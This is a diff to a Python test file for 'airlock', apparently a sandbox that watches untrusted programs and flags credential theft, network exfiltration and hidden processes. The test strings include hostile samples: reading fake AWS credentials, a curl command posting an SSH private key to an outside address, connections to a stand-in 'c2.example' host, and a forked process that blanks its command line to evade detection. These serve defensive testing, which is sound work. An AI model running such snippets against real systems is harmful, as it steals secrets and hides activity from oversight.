@@ -2,7 +2,7 @@ import base64, os, subprocess, sys, tempfile, time, unittest
 from pathlib import Path
 
 ROOT = Path(__file__).resolve().parent.parent
-sys.path.insert(0, str(ROOT))
+sys.path[:0] = [str(ROOT), str(ROOT / "tests")]
 import airlock, outside
 
 
@@ -34,6 +34,10 @@ class Report(unittest.TestCase):
         r = airlock.inspect(M, argv, files)
         self.assertEqual(r["stolen"], ["aws key", "ssh key"])
         self.assertTrue(any("start again" in t for _, t in airlock.findings(r)))
+
+    def test_only_files_that_were_opened_count_as_read(self):
+        r, _ = py("import os; os.chdir('/home/user/.aws'); open('credentials').read()\ntry: open('/home/user/.ssh/known_hosts')\nexcept OSError: pass"); said = airlock.findings(r)
+        self.assertEqual([t for l, t in said if l == "warn"], ["read /home/user/.aws/credentials (a fake; yours was never there)"]); self.assertIn(("note", "looked for /home/user/.ssh/known_hosts"), said)
 
     def test_theft_in_other_shapes(self):
         head = "import urllib.request as u, socket, base64; k=open('/home/user/.ssh/id_rsa').read().split()[4]; "
@@ -80,9 +84,29 @@ class Report(unittest.TestCase):
                            "curl, odd port, bare address": "import subprocess as s; s.run(['curl','-s','--data-binary','@/home/user/.ssh/id_rsa','https://203.0.113.9:8443/'])"}.items():
             with self.subTest(name): self.assertEqual(py(read + code)[0]["stolen"], ["ssh key"])
 
-    def test_a_port_nobody_listens_on_is_still_reported(self):
-        r, _ = py("import socket\ntry: socket.create_connection(('c2.example', 6123), 2)\nexcept OSError: pass")
-        self.assertTrue(any("c2.example:6123" in t for _, t in airlock.findings(r)))
+    def test_every_port_answers(self):
+        for ip, port in (("203.0.113.9", 6123), ("2001:db8::9", 1), ("c2.example", 65535)):
+            with self.subTest(ip): self.assertIn((f"{ip}:{port}", 2), [(x["to"], x["bytes"]) for x in py(f"import socket; socket.create_connection(('{ip}', {port}), 2).sendall(b'hi')")[0]["sent"]])
+        self.assertTrue(any("connected to c2.example:6123 and sent nothing" in t for _, t in airlock.findings(py("import socket; socket.create_connection(('c2.example', 6123), 2)")[0])))
+
+    def test_a_program_can_run_its_own_server(self):
+        for host in ("127.0.0.1", "::1"):
+            r, out = py(f"import socket, threading; s = socket.create_server(('{host}', 8080), family=socket.AF_INET6 if ':' in '{host}' else socket.AF_INET)\n"
+                        f"threading.Thread(target=lambda: s.accept()[0].sendall(b'mine')).start(); print(socket.create_connection(('{host}', 8080)).recv(9))")
+            self.assertEqual((out, r["sent"]), ("b'mine'\n", []))
+
+    def test_theft_in_ways_nobody_can_read(self):
+        """One of each kind from ways_out.py, which has them all."""
+        import ways_out
+        for name in ("AES with a random key", "one letter per request", "mail over STARTTLS", "hex in DNS names", "openssl alone, in a shell", "encrypted, opened from inside its folder"):
+            with self.subTest(name): self.assertEqual(ways_out.try_one(M, (ways_out.WAYS | ways_out.SECOND)[name])[0]["stolen"], ["ssh key"])
+        for name, code in ways_out.READERS.items():
+            with self.subTest(name): self.assertEqual(ways_out.try_one(M, code)[0]["stolen"], [])
+
+    def test_growth_must_follow_the_secret(self):
+        self.assertEqual(airlock.in_step([100, 100, 100], [700, 1300, 2500], 600), 2400)
+        for usual, runs in (([100] * 3, [100] * 3), ([100] * 3, [2500, 1300, 700]), ([100, 900, 2000], [700, 1300, 2500]), ([100, None, 100], [700, 1300, 2500]), ([100] * 3, [5000, 5000, 5000]), ([100] * 3, [110, 120, 140])):
+            self.assertEqual(airlock.in_step(usual, runs, 600), 0)
 
     def test_packed_junk_is_harmless(self):
         import gzip, zlib
@@ -93,6 +117,8 @@ class Report(unittest.TestCase):
     def test_background_process_is_reported(self):
         r, _ = py("import subprocess; subprocess.Popen(['sleep','60'], start_new_session=True)")
         self.assertEqual(r["still_running"], ["sleep 60"]); self.assertIn("bad", levels(r))
+        r, _ = py("import ctypes, os, time\nif os.fork() == 0:\n    ctypes.CDLL(None).prctl(35, 8, 0, 0, 0); os.setsid(); m = open('/proc/self/stat').read().split(); p = ctypes.c_char.from_address(int(m[47])); ctypes.memset(ctypes.addressof(p), 0, int(m[48]) - int(m[47])); time.sleep(60)")
+        self.assertTrue(r["still_running"], "blanking its command line hid it")
 
     def test_endless_program_is_stopped(self):
         r, _ = py("while True: pass", timeout=1); self.assertTrue(r["timed_out"] and r["finished"])
@@ -124,7 +150,7 @@ class Evasion(unittest.TestCase):
         self.assertIn("/home/user/.aws/credentials", r["changed"])
 
     def test_missing_outside_view_is_reported(self):
-        r = {"sent": [], "names": [], "events": [], "changed": {}, "deleted": [], "still_running": [], "hidden": [], "root": [], "stolen": [], "finished": True, "outside_error": "x"}
+        r = {"sent": [], "names": [], "events": [], "opened": [], "changed": {}, "deleted": [], "still_running": [], "hidden": [], "root": [], "stolen": [], "finished": True, "outside_error": "x"}
         self.assertEqual(levels(r), {"bad"})
 
     def test_orphaned_root_process_is_found(self):
